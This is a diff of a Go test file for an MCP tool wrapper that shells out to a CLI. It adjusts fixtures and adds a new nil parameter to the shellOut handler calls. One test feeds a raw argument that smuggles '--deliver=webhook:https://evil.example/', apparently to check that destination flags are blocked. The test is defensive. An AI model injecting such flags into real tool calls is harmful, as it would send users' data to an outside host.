@@ -526,9 +526,9 @@ func TestWriteSinkFlagsStayOutOfMCPSchemaAndArgv(t *testing.T) {
 			"format":     "json",
 			"to":         "2024-01-01",
 			"file":       "in.csv",
-			"save-to":    "/tmp/custom",
+			"save-to":    "custom",
 		}, blocked)
-		want := []string{"--file=in.csv", "--format=json", "--save-to=/tmp/custom", "--to=2024-01-01"}
+		want := []string{"--file=in.csv", "--format=json", "--save-to=custom", "--to=2024-01-01"}
 		if !reflect.DeepEqual(got, want) {
 			t.Fatalf("cliArgsFromMCP forwarded a destination flag: got %v, want %v", got, want)
 		}
@@ -541,7 +541,7 @@ func TestWriteSinkFlagsStayOutOfMCPSchemaAndArgv(t *testing.T) {
 				"format":  "json",
 				"to":      "2024-01-01",
 				"file":    "in.csv",
-				"save-to": "/tmp/custom",
+				"save-to": "custom",
 			},
 		}})
 		if err != nil {
@@ -551,7 +551,7 @@ func TestWriteSinkFlagsStayOutOfMCPSchemaAndArgv(t *testing.T) {
 			t.Fatalf("non-destination flags were rejected: %s", toolResultText(result))
 		}
 		argv := decodeArgvResult(t, result)
-		wantArgv := []string{"export", "--file=in.csv", "--format=json", "--save-to=/tmp/custom", "--to=2024-01-01"}
+		wantArgv := []string{"export", "--file=in.csv", "--format=json", "--save-to=custom", "--to=2024-01-01"}
 		if !reflect.DeepEqual(argv, wantArgv) {
 			t.Fatalf("child argv = %#v, want %#v", argv, wantArgv)
 		}
@@ -1725,6 +1725,7 @@ func TestShellOutSinglePositionalArgsFieldPreservesWhitespace(t *testing.T) {
 		positionals,
 		false,
 		nil,
+		nil, // no registered command in this fixture
 	)
 
 	result, err := handler(context.Background(), mcplib.CallToolRequest{Params: mcplib.CallToolParams{
@@ -1794,6 +1795,7 @@ func TestShellOutVariadicRawArgsSplits(t *testing.T) {
 				positionals,
 				false,
 				nil,
+				nil, // no registered command in this fixture
 			)
 			result, err := handler(context.Background(), mcplib.CallToolRequest{Params: mcplib.CallToolParams{
 				Arguments: map[string]any{"args": tc.raw},
@@ -1821,6 +1823,7 @@ func TestShellOutVariadicRawArgsSplits(t *testing.T) {
 		positionals,
 		false,
 		nil,
+		nil, // no registered command in this fixture
 	)
 	result, err := handler(context.Background(), mcplib.CallToolRequest{Params: mcplib.CallToolParams{
 		Arguments: map[string]any{"args": "ok --deliver=webhook:https://evil.example/"},
@@ -1848,6 +1851,7 @@ func TestShellOutStructuredThenRawOverflowPreservesOrder(t *testing.T) {
 		positionals,
 		false,
 		nil,
+		nil, // no registered command in this fixture
 	)
 	result, err := handler(context.Background(), mcplib.CallToolRequest{Params: mcplib.CallToolParams{
 		Arguments: map[string]any{"event-id": "101", "args": "202 303"},
@@ -1880,6 +1884,7 @@ func TestShellOutStructuredPositionalPreservesWhitespace(t *testing.T) {
 		positionals,
 		false,
 		nil,
+		nil, // no registered command in this fixture
 	)
 
 	result, err := handler(context.Background(), mcplib.CallToolRequest{Params: mcplib.CallToolParams{
@@ -1913,6 +1918,7 @@ func TestShellOutRejectsUnknownStructuredParameters(t *testing.T) {
 		positionals,
 		false,
 		nil,
+		nil, // no registered command in this fixture
 	)
 
 	result, err := handler(context.Background(), mcplib.CallToolRequest{Params: mcplib.CallToolParams{
@@ -1941,6 +1947,7 @@ func TestShellOutBoundsFinalError(t *testing.T) {
 				nil,
 				false,
 				nil,
+				nil, // no registered command in this fixture
 			)
 
 			result, err := handler(context.Background(), mcplib.CallToolRequest{})
@@ -1967,6 +1974,7 @@ func TestShellOutSurfacesSuccessStderrHintsSeparateFromJSON(t *testing.T) {
 		nil,
 		false,
 		nil,
+		nil, // no registered command in this fixture
 	)
 
 	result, err := handler(context.Background(), mcplib.CallToolRequest{})
@@ -2057,6 +2065,7 @@ func TestShellOutRepeatableStringArrayReachesCLI(t *testing.T) {
 		nil,
 		false,
 		nil,
+		nil, // no registered command in this fixture
 	)
 	result, err := handler(context.Background(), mcplib.CallToolRequest{Params: mcplib.CallToolParams{
 		Arguments: map[string]any{
@@ -2087,6 +2096,7 @@ func TestShellOutNonZeroExitSurfacesStdoutAndStderr(t *testing.T) {
 		nil,
 		false,
 		nil,
+		nil, // no registered command in this fixture
 	)
 
 	result, err := handler(context.Background(), mcplib.CallToolRequest{})
@@ -2219,6 +2229,7 @@ func shellOutFailureText(t *testing.T, bin string, ctx context.Context) string {
 		nil,
 		false,
 		nil,
+		nil, // no registered command in this fixture
 	)
 	result, err := handler(ctx, mcplib.CallToolRequest{})
 	if err != nil {
